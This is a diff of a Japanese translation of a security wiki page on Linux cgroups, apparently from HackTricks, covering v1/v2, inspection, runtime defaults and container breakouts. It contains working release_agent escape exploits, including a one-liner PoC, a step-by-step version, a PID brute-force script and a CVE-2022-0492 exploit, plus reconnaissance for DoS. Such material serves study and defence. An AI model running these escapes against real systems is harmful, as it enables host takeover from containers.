@@ -4,77 +4,86 @@
 
 ## <span class="translation-source-anchor" id="overview"></span>概要
 
-Linux の **control groups** は、accounting、制限、優先順位付け、policy enforcement のためにプロセスをまとめてグループ化する、kernel の仕組みです。namespaces が主にリソースの見え方を分離するためのものだとすれば、cgroups は主にプロセス群がそれらのリソースを**どれだけ**消費できるか、場合によっては**どの種類のリソース**とやり取りできるかを管理するためのものです。ユーザーが直接確認することがなくても、containers は常に cgroups に依存しています。これは、現代のほぼすべての runtime が kernel に「これらのプロセスはこの workload に属しており、これらが適用される resource rules である」と伝える方法を必要とするためです。
+Linux の**コントロールグループ**は、プロセスをまとめて、アカウンティング、制限、優先順位付け、ポリシー適用を行うためのカーネル機構です。名前空間が主にリソースの見え方を分離するのに対し、cgroups は主に、プロセスの集合がそれらのリソースを**どれだけ**消費できるか、また場合によっては、**どの種類のリソース**とそもそも相互作用できるかを制御します。ユーザーが直接意識することがなくても、コンテナは常に cgroups に依存しています。これは、ほぼすべての最新ランタイムで、カーネルに「これらのプロセスはこのワークロードに属し、適用されるリソースルールはこれだ」と伝える方法が必要だからです。
 
-このため、container engines は新しい container を独自の cgroup subtree に配置します。プロセスツリーがそこに入ると、runtime は memory に上限を設定し、PID 数を制限し、CPU usage に重み付けを行い、I/O を調整し、device access を制限できます。production environment では、これは multi-tenant safety と基本的な operational hygiene の両方に不可欠です。意味のある resource controls がない container は、memory を使い果たしたり、システムに大量のプロセスを作成したり、CPU や I/O を独占したりして、host や隣接する workloads を不安定にする可能性があります。
+そのため、コンテナエンジンは新しいコンテナを専用の cgroup サブツリーに配置します。プロセスツリーがそこに配置されると、ランタイムはメモリに上限を設け、PID 数を制限し、CPU 使用率に重み付けし、I/O を調整し、デバイスへのアクセスを制限できます。本番環境では、マルチテナントの安全性と基本的な運用衛生の両方に欠かせません。適切なリソース制御がないコンテナは、メモリを使い果たしたり、システムに大量のプロセスを発生させたり、CPU や I/O を独占したりして、ホストや隣接するワークロードを不安定にするおそれがあります。
 
-security の観点では、cgroups は2つの別々の理由で重要です。第一に、不適切な、または存在しない resource limits は、単純な denial-of-service attacks を可能にします。第二に、一部の cgroup features、特に古い **cgroup v1** setups では、container 内から writable だった場合、歴史的に強力な breakout primitives が生み出されてきました。
+セキュリティの観点から見ると、cgroups が重要な理由は2つあります。第一に、不適切なリソース制限や制限の欠如は、単純なサービス拒否攻撃を可能にします。第二に、特に古い**cgroup v1**環境では、一部の cgroup 機能が、コンテナ内から書き込み可能な場合に、歴史的に強力なコンテナ脱出の足掛かりとなってきました。
 
-## v1 Vs v2
+## <span class="translation-source-anchor" id="v1-vs-v2"></span>v1 と v2
 
-現在広く使われている cgroup models には2つの主要なものがあります。**cgroup v1** は複数の controller hierarchies を公開しており、古い exploit writeups では、そこで利用可能だった奇妙で、ときに過度に強力な semantics が扱われることがよくあります。**cgroup v2** は、より統合された hierarchy と、一般的により整理された behavior を導入しています。modern distributions は cgroup v2 を優先する傾向が強まっていますが、mixed または legacy environments も依然として存在するため、実際のシステムを review する際には両方の models が引き続き重要です。
+現在使われている cgroup モデルは大きく2種類あります。**cgroup v1**は複数のコントローラー階層を公開しており、古いエクスプロイトの解説では、そこで利用できる独特で、ときには過剰な権限を持つセマンティクスがしばしば取り上げられています。**cgroup v2**では、より統合された階層が導入され、一般に動作も整理されています。最新のディストリビューションでは cgroup v2 が選ばれる傾向が強まっていますが、v1 と v2 が混在する環境やレガシー環境も依然として存在するため、実システムを調査する際にはどちらのモデルも考慮する必要があります。
 
-この違いが重要なのは、**`release_agent`** の cgroup v1 における abuse など、最も有名な container breakout の事例の一部が、古い cgroup behavior と非常に密接に結び付いているためです。blog で cgroup exploit を見つけ、それを modern な cgroup v2-only system に盲目的に適用する読者は、target 上で実際に可能なことを誤解する可能性があります。
+この違いが重要なのは、cgroup v1 の **`release_agent`** の悪用など、よく知られたコンテナ脱出事例の一部が、古い cgroup の挙動に特有のものだからです。ブログで cgroup のエクスプロイトを見つけ、それを cgroup v2 のみを使用する最新システムに無批判に適用する読者は、対象システムで実際に何が可能なのかを誤解するおそれがあります。
 
-## Inspection
+## <span class="translation-source-anchor" id="inspection"></span>確認
 
-現在の shell がどこにあるかを確認する最も簡単な方法は次のとおりです。
+現在のシェルがどこに属しているかを手早く確認するには、次のコマンドを実行します。
+
 ```bash
 cat /proc/self/cgroup
 findmnt -T /sys/fs/cgroup
 ```
-`/proc/self/cgroup` ファイルには、現在のプロセスに関連付けられた cgroup パスが表示されます。最新の cgroup v2 host では、通常、unified エントリが表示されます。古い host や hybrid host では、複数の v1 controller パスが表示される場合があります。パスがわかったら、`/sys/fs/cgroup` 配下の対応するファイルを調べて、制限と現在の使用状況を確認できます。
 
-cgroup v2 host では、次の commands が役立ちます。
+`/proc/self/cgroup` ファイルには、現在のプロセスに関連付けられている cgroup パスが表示されます。最新の cgroup v2 ホストでは、統合されたエントリが表示されることがよくあります。古いホストやハイブリッドホストでは、複数の v1 コントローラーのパスが表示されることがあります。パスがわかったら、`/sys/fs/cgroup` 以下の対応するファイルを調べて、制限と現在の使用量を確認できます。
+
+cgroup v2 ホストでは、次のコマンドが役立ちます:
+
 ```bash
 ls -l /sys/fs/cgroup
 cat /sys/fs/cgroup/cgroup.controllers
 cat /sys/fs/cgroup/cgroup.subtree_control
 ```
-これらのファイルから、どの controller が存在し、どの controller が子 cgroup に委譲されているかが分かります。この委譲モデルは、rootless および systemd-managed 環境で重要です。ランタイムは、親階層が実際に委譲している cgroup 機能のサブセットしか制御できない場合があるためです。
 
-## Lab
+これらのファイルから、どのコントローラーが存在し、どのコントローラーが子 cgroup に委譲されているかが分かります。この委譲モデルは、rootless 環境や systemd 管理下の環境で重要です。ランタイムが制御できるのは、親階層から実際に委譲された cgroup 機能の範囲に限られる場合があるためです。
 
-実際に cgroups を確認する方法の 1 つは、メモリ制限付きのコンテナを実行することです。
+## <span class="translation-source-anchor" id="lab"></span>実習
+
+実際に cgroup を確認する方法の一つは、メモリ制限付きコンテナを実行することです:
+
 ```bash
 docker run --rm -it --memory=256m debian:stable-slim bash
 cat /proc/self/cgroup
 cat /sys/fs/cgroup/memory.max 2>/dev/null || cat /sys/fs/cgroup/memory.limit_in_bytes 2>/dev/null
 ```
-PID 制限付きコンテナも試せます:
+
+PID 制限付きコンテナを試すこともできます:
+
 ```bash
 docker run --rm -it --pids-limit=64 debian:stable-slim bash
 cat /sys/fs/cgroup/pids.max 2>/dev/null
 ```
-これらの例は、runtime flag と kernel file interface の関連付けに役立つため有用です。runtime は魔法によってルールを強制しているわけではありません。関連する cgroup 設定を書き込み、その後、kernel に process tree に対する強制を任せています。
 
-## Runtime の使用方法
+これらの例は、ランタイムのフラグとカーネルのファイルインターフェースの関係を理解するのに役立ちます。ランタイムが魔法のようにルールを適用しているわけではありません。関連する cgroup 設定を書き込み、その後、カーネルがプロセスツリーに対してルールを適用します。
 
-Docker、Podman、containerd、CRI-O はいずれも、通常の動作の一部として cgroups に依存しています。違いは通常、cgroups を使用するかどうかではなく、**どのデフォルトを選択するか**、**systemd とどのように連携するか**、**rootless delegation がどのように機能するか**、そして **設定のどの程度が engine level と orchestration level のどちらで管理されるか** にあります。
+## <span class="translation-source-anchor" id="runtime-の使用方法"></span><span class="translation-source-anchor" id="runtime-usage"></span>ランタイムでの利用
 
-Kubernetes では、resource requests と limits は最終的に node 上の cgroup 設定になります。Pod YAML から kernel enforcement までの経路は kubelet、CRI runtime、OCI runtime を経由しますが、最終的にルールを適用する kernel mechanism は依然として cgroups です。Incus/LXC 環境でも cgroups は広く使用されています。特に system containers は、より豊富な process tree と、VM に近い運用上の期待を公開することが多いためです。
+Docker、Podman、containerd、CRI-O はいずれも、通常の動作の一環として cgroup を利用します。違いは通常、cgroup を使うかどうかではなく、**どのようなデフォルトを選ぶか**、**systemd とどのように連携するか**、**rootless の委譲がどのように機能するか**、そして**設定のどの程度をエンジンレベルとオーケストレーションレベルのどちらで制御するか**にあります。
 
-## Misconfigurations And Breakouts
+Kubernetes では、リソース要求と制限は最終的にノード上の cgroup 設定になります。Pod の YAML からカーネルによる適用に至るまでには、kubelet、CRI ランタイム、OCI ランタイムを経由しますが、最終的にルールを適用するカーネルの仕組みは、やはり cgroup です。Incus/LXC 環境でも cgroup は広く使われています。特に、システムコンテナではより豊かなプロセスツリーが公開され、運用面でも VM に近いことが期待される場合が多いためです。
 
-cgroup security における古典的な話は、書き込み可能な **cgroup v1 `release_agent`** mechanism です。この model では、attacker が適切な cgroup files に書き込み、`notify_on_release` を有効化し、`release_agent` に保存される path を制御できた場合、cgroup が空になったときに kernel が host の initial namespaces で attacker が選択した path を実行する可能性がありました。そのため、古い writeup では cgroup controller の writability、mount options、namespace/capability conditions に大きな注意が向けられています。
+## <span class="translation-source-anchor" id="misconfigurations-and-breakouts"></span>設定ミスとブレイクアウト
 
-`release_agent` を利用できない場合でも、cgroup の誤りは重要です。過度に広範な device access によって、container から host devices に到達できる可能性があります。memory と PID limits がない場合、単純な code execution が host DoS に発展する可能性があります。rootless scenarios における弱い cgroup delegation は、runtime が実際には制限を適用できなかったにもかかわらず、restriction が存在すると defenders に誤認させることもあります。
+cgroup に関する古典的なセキュリティ上の問題は、書き込み可能な**cgroup v1 の `release_agent`** の仕組みです。このモデルでは、攻撃者が適切な cgroup ファイルに書き込み、`notify_on_release`を有効にし、`release_agent`に保存されるパスを制御できると、cgroup が空になった際に、カーネルがホストの初期名前空間で攻撃者の指定したパスを実行する可能性があります。そのため、古い解説では cgroup コントローラーへの書き込み権限、マウントオプション、名前空間やケイパビリティの条件に大きな注意が払われています。
 
-### `release_agent` の背景
+`release_agent`が利用できない場合でも、cgroup の設定ミスは依然として問題になります。デバイスへのアクセスを過度に許可すると、コンテナからホストデバイスにアクセスできるようになる場合があります。メモリ制限や PID 制限がないと、単純なコード実行がホストの DoS につながる可能性があります。rootless 環境での cgroup 委譲が不十分な場合も、実際にはランタイムが制限を適用できていないにもかかわらず、制限が存在すると防御側が思い込むおそれがあります。
 
-`release_agent` technique は **cgroup v1** にのみ適用されます。基本的な考え方は、cgroup 内の最後の process が終了し、`notify_on_release=1` が設定されている場合、kernel が `release_agent` に保存された path の program を実行するというものです。この実行は **host の initial namespaces** で行われるため、書き込み可能な `release_agent` が container escape primitive になります。
+### <span class="translation-source-anchor" id="release_agent-の背景"></span><span class="translation-source-anchor" id="release_agent-background"></span>`release_agent`の概要
 
-この technique を機能させるには、通常、attacker は以下を必要とします。
+`release_agent`の手法が適用されるのは**cgroup v1**のみです。基本的な仕組みは、cgroup 内の最後のプロセスが終了し、`notify_on_release=1`が設定されていると、カーネルが`release_agent`に保存されたパスのプログラムを実行するというものです。この実行は**ホストの初期名前空間**で行われるため、書き込み可能な`release_agent`がコンテナ脱出の手段になります。
 
-- 書き込み可能な **cgroup v1** hierarchy
-- child cgroup を作成または使用する ability
-- `notify_on_release` を設定する ability
-- `release_agent` に path を書き込む ability
-- host の観点から executable に解決される path
+この手法を機能させるには、攻撃者に通常、次のものが必要です。
 
-### Classic PoC
+- 書き込み可能な**cgroup v1**階層
+- 子 cgroup を作成または使用する権限
+- `notify_on_release`を設定する権限
+- `release_agent`にパスを書き込む権限
+- ホストから見て実行可能ファイルに解決されるパス
 
-historical one-liner PoC は次のとおりです。<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="classic-poc"></span>従来の PoC
+
+歴史的なワンライナー PoC は次のとおりです。<sup>[[1]](#references)</sup>
+
 ```bash
 d=$(dirname $(ls -x /s*/fs/c*/*/r* | head -n1))
 mkdir -p "$d/w"
@@ -91,25 +100,31 @@ sh -c "echo 0 > $d/w/cgroup.procs"
 sleep 1
 cat /o
 ```
-この PoC は、`release_agent` に payload のパスを書き込み、cgroup の release をトリガーし、その後ホスト上で生成された出力ファイルを読み取ります。
 
-### 読みやすい手順
+このPoCはペイロードのパスを`release_agent`に書き込み、cgroupの解放をトリガーし、その後ホスト上で生成された出力ファイルを読み戻します。
 
-同じ考え方を手順に分けると、より理解しやすくなります。<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="読みやすい手順"></span><span class="translation-source-anchor" id="readable-walk-through"></span>手順を追った解説
 
-1. 書き込み可能な cgroup を作成して準備する:
+同じ仕組みを手順に分けると、より理解しやすくなります。<sup>[[1]](#references)</sup>
+
+1. 書き込み可能な cgroup を作成して準備します。
+
 ```bash
 mkdir /tmp/cgrp
 mount -t cgroup -o rdma cgroup /tmp/cgrp    # or memory if available in v1
 mkdir /tmp/cgrp/x
 echo 1 > /tmp/cgrp/x/notify_on_release
 ```
-2. コンテナのファイルシステムに対応するホストパスを特定します：
+
+2. コンテナのファイルシステムに対応するホスト側のパスを特定します。
+
 ```bash
 host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
 echo "$host_path/cmd" > /tmp/cgrp/release_agent
 ```
-3. ホストパスから見える payload を配置する：
+
+3. ホスト側のパスから参照できるペイロードを配置します。
+
 ```bash
 cat <<'EOF' > /cmd
 #!/bin/sh
@@ -117,17 +132,21 @@ ps aux > /output
 EOF
 chmod +x /cmd
 ```
-4. cgroupを空にして実行をトリガーする:
+
+4. cgroup を空にして実行をトリガーします。
+
 ```bash
 sh -c "echo $$ > /tmp/cgrp/x/cgroup.procs"
 sleep 1
 cat /output
 ```
-その結果、payload は host 側で host の root 権限により実行されます。実際の exploit では、payload は通常、proof file を書き込む、reverse shell を起動する、または host の状態を変更します。
 
-### `/proc/<pid>/root` を使用した Relative Path Variant
+その結果、ホストの root 権限でホスト側においてペイロードが実行されます。実際のエクスプロイトでは、通常、ペイロードは証明用ファイルを書き込むか、リバースシェルを起動するか、ホストの状態を変更します。
 
-一部の環境では、container filesystem への host path が明らかでないか、storage driver によって隠されています。その場合、payload path は `/proc/<pid>/root/...` を通じて表現できます。ここで `<pid>` は、現在の container 内のプロセスに属する host PID です。これが、relative-path brute-force variant の基盤です。<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="procpidroot-を使用した-relative-path-variant"></span><span class="translation-source-anchor" id="relative-path-variant-using-procpidroot"></span>`/proc/<pid>/root`を使った相対パスの亜種
+
+環境によっては、コンテナのファイルシステムへのホスト側のパスが分かりにくかったり、ストレージドライバーによって隠されていたりします。その場合、ペイロードのパスは`/proc/<pid>/root/...`を介して指定できます。ここで`<pid>`は、現在のコンテナ内のプロセスに属するホスト PID です。これが相対パスを総当たりする亜種の基礎です。<sup>[[2]](#references)</sup>
+
 ```bash
 #!/bin/sh
 
@@ -158,95 +177,106 @@ echo 1 > ${CGROUP_MOUNT}/${CGROUP_NAME}/notify_on_release
 TPID=1
 while [ ! -f ${OUTPUT_PATH} ]
 do
-if [ $((${TPID} % 100)) -eq 0 ]
-then
-echo "Checking pid ${TPID}"
-if [ ${TPID} -gt ${MAX_PID} ]
-then
-echo "Exiting at ${MAX_PID}"
-exit 1
-fi
-fi
-echo "/proc/${TPID}/root${PAYLOAD_PATH}" > ${CGROUP_MOUNT}/release_agent
-sh -c "echo \$\$ > ${CGROUP_MOUNT}/${CGROUP_NAME}/cgroup.procs"
-TPID=$((${TPID} + 1))
+  if [ $((${TPID} % 100)) -eq 0 ]
+  then
+    echo "Checking pid ${TPID}"
+    if [ ${TPID} -gt ${MAX_PID} ]
+    then
+      echo "Exiting at ${MAX_PID}"
+      exit 1
+    fi
+  fi
+  echo "/proc/${TPID}/root${PAYLOAD_PATH}" > ${CGROUP_MOUNT}/release_agent
+  sh -c "echo \$\$ > ${CGROUP_MOUNT}/${CGROUP_NAME}/cgroup.procs"
+  TPID=$((${TPID} + 1))
 done
 
 sleep 1
 cat ${OUTPUT_PATH}
 ```
-ここで重要なtrickは brute force そのものではなく、path の形式です。`/proc/<pid>/root/...` を使うと、直接の host storage path が事前に分かっていなくても、kernel は host namespace から container filesystem 内の file を解決できます。
 
-### CVE-2022-0492 Variant
+ここで重要なのは総当たりそのものではなく、パスの形式です。`/proc/<pid>/root/...`を使うと、直接のホスト側ストレージパスが事前に分からなくても、カーネルはホストの名前空間からコンテナのファイルシステム内のファイルを解決できます。
 
-2022年、CVE-2022-0492 により、cgroup v1 の `release_agent` への書き込み時に、**initial** user namespace における `CAP_SYS_ADMIN` の有無が正しく確認されていないことが明らかになりました。これにより、脆弱な kernel ではこの technique をより容易に実行できました。cgroup hierarchy を mount できる container process は、host user namespace ですでに privileged でなくても `release_agent` に書き込めたためです。<sup>[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="cve-2022-0492-variant"></span>CVE-2022-0492の亜種
 
-Minimal exploit:
+2022年、CVE-2022-0492により、cgroup v1 の`release_agent`への書き込み時に、**初期**ユーザー名前空間における`CAP_SYS_ADMIN`の確認が適切に行われていなかったことが明らかになりました。このため、脆弱なカーネルではこの手法をはるかに実行しやすくなりました。cgroup 階層をマウントできるコンテナプロセスは、ホストのユーザー名前空間ですでに特権を持っていなくても、`release_agent`に書き込めました。<sup>[[3]](#references)</sup>
+
+最小限のエクスプロイト：
+
 ```bash
 apk add --no-cache util-linux
 unshare -UrCm sh -c '
-mkdir /tmp/c
-mount -t cgroup -o memory none /tmp/c
-echo 1 > /tmp/c/notify_on_release
-echo /proc/self/exe > /tmp/c/release_agent
-(sleep 1; echo 0 > /tmp/c/cgroup.procs) &
-while true; do sleep 1; done
+  mkdir /tmp/c
+  mount -t cgroup -o memory none /tmp/c
+  echo 1 > /tmp/c/notify_on_release
+  echo /proc/self/exe > /tmp/c/release_agent
+  (sleep 1; echo 0 > /tmp/c/cgroup.procs) &
+  while true; do sleep 1; done
 '
 ```
-脆弱な kernel では、host が host root 権限で `/proc/self/exe` を実行します。
 
-実際に悪用するには、まず環境に書き込み可能な cgroup-v1 path や危険な device access が引き続き公開されているか確認します。
+脆弱なカーネルでは、ホストがホストの root 権限で`/proc/self/exe`を実行します。
+
+実際の悪用を試みる場合は、まず環境内で書き込み可能な cgroup v1 のパスや危険なデバイスアクセスが依然として公開されているか確認します：
+
 ```bash
 mount | grep cgroup
 find /sys/fs/cgroup -maxdepth 3 -name release_agent 2>/dev/null -exec ls -l {} \;
 find /sys/fs/cgroup -maxdepth 3 -writable 2>/dev/null | head -n 50
 ls -l /dev | head -n 50
 ```
-`release_agent` が存在し、書き込み可能なら、すでに legacy-breakout の領域に入っています:
+
+`release_agent`が存在し、書き込み可能なら、すでにレガシーなコンテナ脱出が可能な状態です：
+
 ```bash
 find /sys/fs/cgroup -maxdepth 3 -name notify_on_release 2>/dev/null
 find /sys/fs/cgroup -maxdepth 3 -name cgroup.procs 2>/dev/null | head
 ```
-cgroup パス自体から escape が得られない場合、次に実用的な用途となるのは、多くの場合、denial of service または reconnaissance です。
+
+cgroup のパスから脱出できない場合、次に現実的な用途となるのは、多くの場合、サービス妨害や偵察です：
+
 ```bash
 cat /sys/fs/cgroup/pids.max 2>/dev/null
 cat /sys/fs/cgroup/memory.max 2>/dev/null
 cat /sys/fs/cgroup/cpu.max 2>/dev/null
 ```
-これらのコマンドを使うと、workload に fork-bomb を実行する余地があるか、メモリを積極的に消費できるか、または書き込み可能な legacy cgroup interface を悪用できるかをすばやく確認できます。
 
-## チェック
+これらのコマンドを使えば、ワークロードに fork bomb を実行したり、メモリを大量消費したり、書き込み可能なレガシー cgroup インターフェースを悪用したりできる余地があるかどうかを素早く確認できます。
 
-target を確認する際、cgroup checks の目的は、使用されている cgroup model、container から書き込み可能な controller paths が見えるかどうか、そして `release_agent` のような古い breakout primitives がそもそも関係するかどうかを把握することです。
+## <span class="translation-source-anchor" id="チェック"></span><span class="translation-source-anchor" id="checks"></span>確認項目
+
+対象を調査する際、cgroup の確認は、どの cgroup モデルが使われているか、コンテナから書き込み可能なコントローラーパスが見えるか、また`release_agent`のような古い脱出手段がそもそも関係するかを把握するために行います。
+
 ```bash
 cat /proc/self/cgroup                                      # Current process cgroup placement
 mount | grep cgroup                                        # cgroup v1/v2 mounts and mount options
 find /sys/fs/cgroup -maxdepth 3 -name release_agent 2>/dev/null   # Legacy v1 breakout primitive
 cat /proc/1/cgroup                                         # Compare with PID 1 / host-side process layout
 ```
-ここで注目すべき点:
 
-- `mount | grep cgroup` に **cgroup v1** が表示される場合、古い breakout writeup の関連性が高くなります。
-- `release_agent` が存在し、到達可能な場合、直ちに詳しく調査する価値があります。
-- 参照可能な cgroup hierarchy が writable で、コンテナにも強力な capabilities がある場合、その環境はより詳細にレビューする必要があります。
+注目すべき点：
 
-**cgroup v1**、writable な controller mount、さらに強力な capabilities または弱い seccomp/AppArmor protection を持つコンテナが見つかった場合、その組み合わせには注意深く対処する必要があります。cgroups は退屈な resource-management の話として扱われることが多いものの、歴史的には最も示唆に富む container escape chain の一部となってきました。これはまさに、「resource control」と「host influence」の境界が、想定されていたほど常に明確ではなかったためです。
+- `mount | grep cgroup`の結果に**cgroup v1**が表示される場合、古いコンテナ脱出に関する解説がより参考になります。
+- `release_agent`が存在し、アクセス可能なら、すぐに詳しく調査する価値があります。
+- 見えている cgroup 階層が書き込み可能で、コンテナにも強力なケイパビリティがある場合は、環境をより慎重に調査する必要があります。
 
-## Runtime Defaults
+**cgroup v1**、書き込み可能なコントローラーのマウント、さらに強力なケイパビリティを持つコンテナ、または seccomp/AppArmor の保護が弱いコンテナが見つかった場合は、その組み合わせに注意深く対処する必要があります。cgroup は退屈なリソース管理の話題として扱われがちですが、歴史的には、コンテナ脱出の中でも特に示唆に富む一連の攻撃経路に関わってきました。「リソース制御」と「ホストへの影響」の境界は、想定されていたほど明確ではなかったからです。
 
-| Runtime / platform | Default state | Default behavior | Common manual weakening |
+## <span class="translation-source-anchor" id="runtime-defaults"></span>実行時のデフォルト設定
+
+| ランタイム／プラットフォーム | デフォルトの状態 | デフォルトの動作 | よくある手動での弱体化 |
 | --- | --- | --- | --- |
-| Docker Engine | デフォルトで有効 | コンテナは自動的に cgroups に配置されます。resource limit は、flags で設定しない限り任意です | `--memory`、`--pids-limit`、`--cpus`、`--blkio-weight`、`--device`、`--privileged` の省略 |
-| Podman | デフォルトで有効 | `--cgroups=enabled` がデフォルトです。cgroup namespace のデフォルトは cgroup version により異なります（cgroup v2 では `private`、一部の cgroup v1 setup では `host`） | `--cgroups=disabled`、`--cgroupns=host`、緩和された device access、`--privileged` |
-| Kubernetes | デフォルトで Runtime 経由で有効 | Pod とコンテナは node Runtime によって cgroups に配置されます。fine-grained な resource control は `resources.requests` / `resources.limits` に依存します | resource requests/limits の省略、privileged な device access、host-level Runtime misconfiguration |
-| containerd / CRI-O | デフォルトで有効 | cgroups は通常の lifecycle management の一部です | device control を緩和する直接的な Runtime config、または legacy の writable な cgroup v1 interface の公開 |
+| Docker Engine | デフォルトで有効 | コンテナは自動的に cgroup に配置されます。フラグで設定しない限り、リソース制限は任意です | `--memory`、`--pids-limit`、`--cpus`、`--blkio-weight`、`--device`、`--privileged`を省略 |
+| Podman | デフォルトで有効 | `--cgroups=enabled`がデフォルトです。cgroup名前空間のデフォルトはcgroupのバージョンによって異なります（cgroup v2では`private`、一部のcgroup v1環境では`host`）。 | `--cgroups=disabled`、`--cgroupns=host`、緩和されたデバイスアクセス、`--privileged` |
+| Kubernetes | デフォルトでランタイムを通じて有効 | Podとコンテナはノードのランタイムによってcgroupに配置されます。きめ細かなリソース制御は`resources.requests` / `resources.limits`に依存します。 | リソース要求／制限の省略、特権付きデバイスアクセス、ホストレベルのランタイム設定ミス |
+| containerd／CRI-O | デフォルトで有効 | cgroupは通常のライフサイクル管理の一部です | デバイス制御を緩和する、または書き込み可能なレガシーcgroup v1インターフェースを公開する、ランタイムの直接設定 |
 
-重要な違いは、**cgroup の存在**は通常デフォルトである一方、**有用な resource constraint** は明示的に設定しない限り任意であることです。
+重要な違いは、**cgroupの存在**は通常デフォルトである一方、**有用なリソース制約**は明示的に設定しない限り、しばしば任意であるという点です。
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [Understanding Docker container escapes](https://blog.trailofbits.com/2019/07/19/understanding-docker-container-escapes/)
-- [2] [Privileged Container Escape - Control Groups release_agent](http://blog.ajxchapman.com/containers/2020/11/19/privileged-container-escape.html)
-- [3] [New Linux Vulnerability CVE-2022-0492 Affecting Cgroups: Can Containers Escape?](https://unit42.paloaltonetworks.com/cve-2022-0492-cgroups/)
+- [1] [Dockerコンテナエスケープの理解](https://blog.trailofbits.com/2019/07/19/understanding-docker-container-escapes/)
+- [2] [特権コンテナのエスケープ - Control Groups release_agent](https://blog.ajxchapman.com/posts/2020/11/19/privileged-container-escape.html)
+- [3] [cgroupに影響する新たなLinux脆弱性CVE-2022-0492：コンテナはエスケープできるのか？](https://unit42.paloaltonetworks.com/cve-2022-0492-cgroups/)
 
 {{#include ../../../../banners/hacktricks-training.md}}
